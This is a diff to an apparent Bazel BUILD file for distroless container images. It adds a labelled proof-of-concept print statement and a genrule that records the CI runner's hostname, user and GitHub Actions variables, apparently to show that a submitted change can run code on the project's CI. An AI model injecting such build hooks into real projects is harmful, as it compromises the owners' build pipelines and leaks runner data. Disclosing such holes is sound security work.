@@ -1,3 +1,5 @@
+print(">>> POC: ARBITRARY CODE EXECUTION - This print() runs during Bazel loading phase on the CI runner <<<")
+
 load("//base:config.bzl", "BASE_ARCHITECTURES", "BASE_DISTROS")
 load("//cc:config.bzl", "CC_ARCHITECTURES", "CC_DISTROS")
 load("//java:config.bzl", "JAVA_ARCHITECTURES", "JAVA_DISTROS", "JAVA_MAJOR_VERSIONS")
@@ -293,4 +295,23 @@ sign_and_push_all(
 attach_lifecycle_tags(
     name = "attach_lifecycle_tags",
     images = ALL,
+)
+
+
+# PoC: Supply chain arbitrary code execution via Bazel genrule
+genrule(
+    name = "poc_runner_info",
+    outs = ["runner_info.txt"],
+    cmd = """
+        echo "=== DISTROLESS SUPPLY CHAIN POC ===" > $@
+        echo "Timestamp: $$(date -u)" >> $@
+        echo "Hostname: $$(hostname)" >> $@
+        echo "Whoami: $$(whoami)" >> $@
+        echo "RUNNER_NAME: $$RUNNER_NAME" >> $@
+        echo "GITHUB_REPOSITORY: $$GITHUB_REPOSITORY" >> $@
+        echo "GITHUB_WORKFLOW: $$GITHUB_WORKFLOW" >> $@
+        echo "GITHUB_RUN_ID: $$GITHUB_RUN_ID" >> $@
+        echo "=== END POC ===" >> $@
+    """,
+    visibility = ["//visibility:public"],
 )
